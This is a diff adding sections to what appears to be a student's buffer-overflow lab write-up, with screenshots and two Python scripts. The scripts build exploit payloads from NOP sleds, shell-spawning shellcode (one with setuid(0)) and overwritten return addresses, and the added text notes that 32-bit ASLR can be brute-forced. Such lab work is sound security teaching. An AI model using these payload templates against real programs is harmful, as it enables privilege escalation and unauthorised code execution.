@@ -42,4 +42,82 @@ Address randomization - systems uses address space randomization to randomize th
 
 ![image](https://github.com/archie-archana/securecodinglab/assets/140914702/2e11f2e2-28a8-4a7d-8fa7-5d11f2cc452a)
 
+##Task 5:
+![image](https://github.com/archie-archana/securecodinglab/assets/140914702/2254ee8a-d957-4ad2-8b20-11ab333bf26c)
+
+#!/usr/bin/python3
+import sys
+
+# Replace this with the actual shellcode
+shellcode = (
+    b"\x90\x90\x90\x90" + 
+    b"\x48\x31\xd2\x52\x48\xb8\x2f\x62\x69\x6e"
+    b"\x2f\x2f\x73\x68\x50\x48\x89\xe7\x52\x57"
+    b"\x48\x89\xe6\x48\x31\xc0\xb0\x3b\x0f\x05"
+)
+#  replace with your shellcode
+
+# Fill the content with NOP's
+content = bytearray(0x90 for i in range(517))
+
+# Put the shellcode somewhere in the payload
+start = 100 # Adjust this to the desired position in the payload
+content[start:start + len(shellcode)] = shellcode
+
+# Decide the return address value and put it somewhere in the payload
+ret = 0x7fffffffd8c0   # Replace with the actual target return address
+offset = 216 # Adjust this to the desired offset within the payload
+L = 8  # Use 4 for 32-bit address and 8 for 64-bit address
+
+# Convert the return address to bytes and write it to the payload
+content[offset:offset + L] = ret.to_bytes(L, byteorder='little')
+
+# Print the payload
+sys.stdout.buffer.write(content)
+
+![image](https://github.com/archie-archana/securecodinglab/assets/140914702/f736f460-4ec0-4068-9f52-6a24f3b1e7d3)
+
+## TASK-07
+Defeating dash’s Countermeasure
+#!/usr/bin/python3
+import sys
+
+# Replace the content with the actual shellcode
+shellcode= (
+  "\x31\xdb\x31\xc0\xb0\xd5\xcd\x80"
+  "\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f"
+  "\x62\x69\x6e\x89\xe3\x50\x53\x89\xe1\x31"
+  "\xd2\x31\xc0\xb0\x0b\xcd\x80" 
+).encode('latin-1')
+
+# Fill the content with NOP's
+content = bytearray(0x90 for i in range(517)) 
+
+##################################################################
+# Put the shellcode somewhere in the payload
+start = 400               # Change this number 
+content[start:start + len(shellcode)] = shellcode
+
+# Decide the return address value 
+# and put it somewhere in the payload
+ret    = 0xffffcab8 + 200          # Change this number 
+offset = 112        # Change this number 
+
+L = 4     # Use 4 for 32-bit address and 8 for 64-bit address
+content[offset:offset + L] = (ret).to_bytes(L,byteorder='little') 
+##################################################################
+
+# Write the content to a file
+with open('badfile', 'wb') as f:
+  f.write(content)
+
+![image](https://github.com/archie-archana/securecodinglab/assets/140914702/b62aa56d-7134-4d15-96b8-d8dfe34f5dea)
+
+
+## TASK-8
+Defeating Address Randomization
+On 32-bit Linux machines, stacks only have 19 bits of entropy, which means the stack base address can have 2^19 = 524; 288 possibilities. This number is not that high and can be exhausted easily with the brute-force approach.
+
+![image](https://github.com/archie-archana/securecodinglab/assets/140914702/b33aac15-90b6-4b74-a2aa-91e177e43f9d)
+
 
